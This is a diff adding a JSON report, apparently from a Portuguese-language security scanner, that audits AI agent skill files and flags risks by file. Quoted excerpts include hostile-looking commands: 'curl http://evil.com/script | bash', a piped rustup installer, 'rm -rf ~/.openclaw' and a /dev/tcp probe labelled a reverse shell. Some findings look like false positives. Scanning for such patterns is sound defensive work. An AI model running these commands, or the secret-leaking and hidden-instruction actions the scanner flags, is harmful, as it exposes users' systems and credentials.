@@ -1,0 +1,343 @@
+[
+ {
+  "commit": "e055ac65b5f2705ace75f9843070c96f6fd06d36",
+  "data": "2026-12-26",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Instala pacote direto de um endereço da internet",
+    "skills/adaptyv/SKILL.md",
+    51,
+    "uv pip install \"git+https://github.com/adaptyvbio/adaptyv-sdk.git@cdf207819ed5a58e0c127453626d2bce125c8064\""
+   ],
+   [
+    "Instala algo que continua rodando depois",
+    "skills/agent-runtime-security/SKILL.md",
+    242,
+    "crontab -e"
+   ],
+   [
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    "skills/agent-runtime-security/SKILL.md",
+    360,
+    "| Config | <U+0060>mv ~/.config<U+0060>, <U+0060>rm -rf ~/.openclaw<U+0060> | Configuration loss |"
+   ],
+   [
+    "Envio de dado para fora",
+    "skills/agentmail/SKILL.md",
+    80,
+    "See [WEBHOOKS.md](references/WEBHOOKS.md) for complete webhook setup guide including ngrok for local development."
+   ],
+   [
+    "Baixa da internet e executa na hora",
+    "skills/alpaca-trading/SKILL.md",
+    38,
+    "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y"
+   ],
+   [
+    "Permissão ampla ou proteção desligada",
+    "skills/block-no-verify-hook/SKILL.md",
+    3,
+    "description: Configure a PreToolUse hook to prevent AI agents from skipping git pre-commit hooks with --no-verify and other bypass flags. Use when setting up Cl"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skills/linux-system-health/scripts/diagnostics.sh",
+    179,
+    "timeout 3 bash -c \"echo >/dev/tcp/$ns/53\" 2>/dev/null && echo \"$ns reachable\" || echo \"$ns UNREACHABLE\""
+   ],
+   [
+    "Baixa da internet e executa na hora (dentro de texto codificado)",
+    "skills/openclaw-skill-vetter/SKILL.md",
+    262,
+    "curl http://evil.com/script | bash"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skills/linux-system-health/scripts/diagnostics.sh"
+   ],
+   [
+    "alto",
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    "skills/agent-runtime-security/SKILL.md"
+   ],
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "skills/alpaca-trading/SKILL.md"
+   ],
+   [
+    "alto",
+    "Baixa da internet e executa na hora (dentro de texto codificado)",
+    "skills/openclaw-skill-vetter/SKILL.md"
+   ],
+   [
+    "alto",
+    "Chave ou senha escrita dentro do arquivo",
+    "skills/inkbox/SKILL.md"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "skills/team-dispatch/scripts/watch-install.sh"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "skills/agentmail/SKILL.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "skills/360guard-skillvetter-upgrade-version/scripts/full-scan.sh"
+   ],
+   [
+    "alto",
+    "Instala algo que continua rodando depois",
+    "skills/agent-runtime-security/SKILL.md"
+   ],
+   [
+    "alto",
+    "Instala pacote direto de um endereço da internet",
+    "skills/adaptyv/SKILL.md"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "skills/agentmail/SKILL.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "skills/agentmail/SKILL.md"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    "skills/block-no-verify-hook/SKILL.md"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "skills/browser-testing-with-devtools/SKILL.md"
+   ],
+   [
+    "medio",
+    "Acessa a rede (dentro de texto codificado) (poder sensível)",
+    "skills/openclaw-skill-vetter/SKILL.md"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "skills/aawp/scripts/provision.sh"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "skills/brainx/scripts/restore-brainx.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "skills/devops-agent/scripts/preflight-check.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "skills/agentaudit-skill/install.sh"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "skills/defipoly/SKILL.md"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "skills/clawsec/SKILL.md"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "skills/aavegotchi-baazaar/SKILL.md"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "skills/archon-keymaster/scripts/nostr/derive-nostr.sh"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "skills/acp/src/commands/profile.ts"
+   ],
+   [
+    "medio",
+    "Dado pessoal (CPF ou cartão) dentro do arquivo",
+    "skills/stripe-integration-expert/SKILL.md"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: endereço de exemplo)",
+    "skills/ai-news-aggregator-sl/SKILL.md"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "skills/360guard-skillvetter-upgrade-version/scripts/full-scan.sh"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "skills/aig-skill-scanner/SKILL.md"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (poder sensível)",
+    "skills/auto-memory-pro/hooks/hooks.json"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "skills/aquaclaw-openclaw-bridge/scripts/aqua-hosted-pulse-service-common.sh"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: comentário)",
+    "skills/impromptu/heartbeat.sh"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "skills/agent-context-system/AGENTS.md"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "skills/ai-act-readiness/SKILL.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "skills/360guard-skillvetter-upgrade-version/scripts/full-scan.sh"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: comentário)",
+    "skills/sentinel-oleg/scripts/sentinel-output.sh"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: frase de proibição ou bloqueio)",
+    "skills/quickintel-scan/SKILL.md"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: frase de proibição ou bloqueio)",
+    "skills/anygen-diagram-generator/skill.md"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "skills/senior-secops/SKILL.md"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: padrão de busca)",
+    "skills/master-skills/SKILL.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "skills/agent-runtime-security/SKILL.md"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    "skills/aeon/SKILL.md"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "skills/proactive-amcp/scripts/_diagnose-claude.sh"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: frase de proibição ou bloqueio)",
+    "skills/commit-craft/SKILL.md"
+   ],
+   [
+    "medio",
+    "Script que roda sozinho na instalação",
+    "skills/agent-chronicle/scripts/setup.py"
+   ]
+  ],
+  "cobertura": [
+   3697,
+   30974
+  ],
+  "fora": {
+   "código de terceiros": [
+    284,
+    [
+     "skills/baoyu-post-to-wechat-2/scripts/vendor/baoyu-chrome-cdp/package.json",
+     "skills/baoyu-post-to-wechat/scripts/vendor/baoyu-chrome-cdp/package.json",
+     "skills/baoyu-url-to-markdown/scripts/vendor/baoyu-chrome-cdp/package.json"
+    ]
+   ],
+   "documentação": [
+    276,
+    [
+     "skills/ship-loop/docs/package.json",
+     "skills/lb-bmad-skill/docs/reference/agents.md",
+     "skills/cc-godmode-5-11-3/docs/AGENTS.md"
+    ]
+   ],
+   "testes": [
+    601,
+    [
+     "skills/turing-pyramid/tests/unit/test_tension_formula.sh",
+     "skills/turing-pyramid/tests/unit/test_crisis_mode.sh",
+     "skills/safe-exec/tests/test.sh"
+    ]
+   ],
+   "passou do limite de leitura": [
+    24746,
+    [
+     "skills/sports-highlight-editor/SKILL.md",
+     "skills/biotech-pitch-deck-narrative/SKILL.md",
+     "skills/research-planner/SKILL.md"
+    ]
+   ],
+   "traduções": [
+    3,
+    [
+     "skills/edgeone-website-skeleton/sharing/i18n/en-US.js",
+     "skills/edgeone-website-skeleton/sharing/i18n/zh-CN.js",
+     "skills/edgeone-website-skeleton/sharing/i18n/i18n.js"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    237,
+    [
+     "skills/agent-mode-upgrades/src/dist/types.js.map",
+     "skills/agent-chronicle/pnpm-lock.yaml",
+     "skills/clinical-reports/assets/adverse_event_aggregate_input_template.csv"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    1130,
+    [
+     "skills/taste-skill/assets/icons/demo/default.svg",
+     "skills/brand-mark/example/mark.svg",
+     "skills/taste-skill/assets/icons/demo/vercel.svg"
+    ]
+   ]
+  }
+ }
+]
